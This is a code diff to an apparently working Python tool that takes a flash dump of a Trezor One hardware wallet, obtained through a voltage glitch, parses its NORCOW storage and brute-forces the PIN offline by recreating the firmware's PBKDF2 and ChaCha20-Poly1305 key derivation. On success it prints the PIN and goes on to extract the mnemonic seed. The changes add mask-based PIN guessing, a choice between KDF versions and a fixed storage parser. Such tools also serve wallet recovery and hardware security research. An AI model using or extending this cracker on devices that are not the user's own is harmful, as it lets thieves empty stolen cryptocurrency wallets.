@@ -16,11 +16,14 @@ and the sector image comes from the glitch-2 flash dump at 0x08008000.
 import argparse
 import hashlib
 import hmac
+import itertools
 import struct
 import sys
 import time
 
 from Crypto.Cipher import ChaCha20_Poly1305
+
+import bl_norcow_parse as norcow   # reuse the one correct norcow walker (ALIGN=4 on the F2 build)
 
 
 NORCOW_MAGIC = 0x3243524E
@@ -32,39 +35,42 @@ K_MNEMONIC = 0x0102
 
 
 def parse_items(img: bytes) -> dict:
-    magic, ver = struct.unpack_from('<II', img, 0)
-    if magic != NORCOW_MAGIC:
-        sys.exit(f'bad norcow magic 0x{magic:08X} (expected NRC2) — '
+    # NORCOW is append-only / copy-on-write: a key is "updated" by marking the old
+    # entry deleted (key 0x0000) and appending a new one, so the ACTIVE value is the
+    # LAST non-deleted entry with that key. Reuse bl_norcow_parse.walk (F2 ALIGN=4),
+    # which skips deleted items and stops at free space — the old inline parser assumed
+    # 16-byte blocks and broke on the first deleted item.
+    magic = img[:4]
+    if magic != b'NRC2':
+        sys.exit(f'bad norcow magic {magic!r} (expected b"NRC2") — '
                  f'wrong offset or corrupted dump')
-    off = 8
     items = {}
-    while off + BLOCK <= len(img):
-        key, ln = struct.unpack_from('<HH', img, off)
-        if key == 0xFFFF:            # free space
-            break
-        if key == 0x0000:            # deleted
-            break
-        if ln <= SMALL_ITEM_MAX:
-            data = img[off + 4: off + 4 + ln]
-            off += BLOCK
-        else:
-            data_start = off + BLOCK
-            nfull = ln // BLOCK
-            rest = ln - nfull * BLOCK
-            data = img[data_start: data_start + ln]
-            off = data_start + nfull * BLOCK
-            off += BLOCK if rest == 0 else BLOCK
-        items[key] = data
+    for off, key, ln, val in norcow.walk(img, 8):
+        if key == 0x0000 or ln < 0:   # deleted entry, or a resync-skipped junk region
+            continue
+        items[key] = val              # COW: last write wins
     return items
 
 
-def try_pin(pin: str, hw_salt: bytes, edek_entry: bytes):
+def _kek_keiv(pin: str, hw_salt: bytes, salt4: bytes, version: int):
+    """Derive (kek, keiv) exactly as the firmware does, by storage version.
+    v5 (set_pin/stretch_pin on a no-Optiga Trezor One): kek = PBKDF2 block1 @20000 iters,
+       keiv = 12 zero bytes (reference/storage_storage.c set_pin + stretch_pin).
+    v<=4 (derive_kek_v4): kek = PBKDF2 block1 @10000, keiv = PBKDF2 block2 @10000
+       (a single pbkdf2 dklen=44 yields block1||block2)."""
+    if version >= 5:
+        kek = hashlib.pbkdf2_hmac('sha256', pin.encode(), hw_salt + salt4, 20000, dklen=32)
+        return kek, b'\x00' * 12
+    dk = hashlib.pbkdf2_hmac('sha256', pin.encode(), hw_salt + salt4, 10000, dklen=44)
+    return dk[:32], dk[32:44]
+
+
+def try_pin(pin: str, hw_salt: bytes, edek_entry: bytes, version: int = 5):
     """Returns (dek, sak) if the PIN is correct, else None."""
     salt4 = edek_entry[:4]
     ekeys = edek_entry[4:52]
     pvc = edek_entry[52:60]
-    dk = hashlib.pbkdf2_hmac('sha256', pin.encode(), hw_salt + salt4, 10000, dklen=44)
-    kek, keiv = dk[:32], dk[32:44]
+    kek, keiv = _kek_keiv(pin, hw_salt, salt4, version)
     c = ChaCha20_Poly1305.new(key=kek, nonce=keiv)
     keys = c.decrypt(ekeys)
     # recompute the tag the only way pycryptodome offers
@@ -91,16 +97,35 @@ def main():
     ap.add_argument('image')
     ap.add_argument('--pin')
     ap.add_argument('--brute', help='PIN range like 0000-9999')
+    ap.add_argument('--mask', help="known-digit mask, '?' = unknown, e.g. 12345678?? "
+                                    "or 1?3?5?7?9? (only the ? positions are brute-forced)")
+    ap.add_argument('--alphabet', default='123456789',
+                    help="digits tried for each '?' (Trezor keypad is 1-9; use 0123456789 to include 0)")
     ap.add_argument('--uid', required=True, help='12-byte UID hex')
     ap.add_argument('--otp3', default='ff' * 32, help='OTP block 3 hex')
+    ap.add_argument('--kdf', choices=['auto', 'v4', 'v5', 'both'], default='auto',
+                    help='which key-derivation to try: auto=by storage version, '
+                         'or force v4 / v5, or both (an upgraded dump may keep EDEK_PVC in v4)')
     args = ap.parse_args()
 
     img = open(args.image, 'rb').read()
     items = parse_items(img)
     print(f'parsed {len(items)} entries: ' +
           ', '.join(f'{k:04X}({len(v)}B)' for k, v in sorted(items.items())))
-    if K_VERSION in items:
-        print(f'storage version = {struct.unpack("<I", items[K_VERSION])[0]}')
+    K_UNAUTH_VERSION = 0x0008   # plaintext 4-byte version (K_VERSION 0x0004 is the 32-byte encrypted copy)
+    version = 5
+    if K_UNAUTH_VERSION in items and len(items[K_UNAUTH_VERSION]) == 4:
+        version = struct.unpack("<I", items[K_UNAUTH_VERSION])[0]
+    if args.kdf == 'v4':
+        kdf_versions = [4]
+    elif args.kdf == 'v5':
+        kdf_versions = [5]
+    elif args.kdf == 'both':
+        kdf_versions = [5, 4]
+    else:                                # auto: by storage version
+        kdf_versions = [version]
+    print(f'storage version = {version}; trying KDF(s): ' +
+          ', '.join('v5 (stretch_pin, 20000, zero IV)' if v >= 5 else 'v4 (pbkdf2 10000 x2)' for v in kdf_versions))
     if K_EDEK_PVC not in items or len(items[K_EDEK_PVC]) != 60:
         sys.exit('missing/bad (0,2) EDEK entry')
 
@@ -108,22 +133,44 @@ def main():
                              bytes.fromhex(args.otp3)).digest()
 
     candidates = []
+    total = None
     if args.pin:
-        candidates.append(args.pin)
+        candidates = [args.pin]; total = 1
+    elif args.mask:
+        mask = args.mask; alpha = args.alphabet
+        qpos = [i for i, c in enumerate(mask) if c == '?']
+        if not qpos:
+            candidates = [mask]; total = 1
+        else:
+            total = len(alpha) ** len(qpos)
+            print(f'mask {mask!r}: {len(qpos)} unknown of {len(mask)} digits, '
+                  f'alphabet {alpha!r} -> {total} candidates')
+            base = list(mask)
+            def _gen():
+                for combo in itertools.product(alpha, repeat=len(qpos)):
+                    for p, c in zip(qpos, combo):
+                        base[p] = c
+                    yield ''.join(base)
+            candidates = _gen()
     elif args.brute:
         lo, hi = args.brute.split('-')
+        total = int(hi) - int(lo) + 1
         candidates = (f'{i:0{len(hi)}d}' for i in range(int(lo), int(hi) + 1))
     else:
-        sys.exit('need --pin or --brute')
+        sys.exit('need --pin, --mask, or --brute')
 
     t0 = time.time()
     n = 0
     for pin in candidates:
         n += 1
-        got = try_pin(pin, hw_salt, items[K_EDEK_PVC])
+        got = None; hit_ver = None
+        for v in kdf_versions:
+            got = try_pin(pin, hw_salt, items[K_EDEK_PVC], v)
+            if got:
+                hit_ver = v; break
         if got:
             dek, sak = got
-            print(f'*** PIN FOUND: {pin}  ({n} candidates, '
+            print(f'*** PIN FOUND: {pin}  (KDF v{hit_ver}, {n} candidates, '
                   f'{time.time() - t0:.1f}s)')
             for key in (K_MNEMONIC,):
                 if key in items:
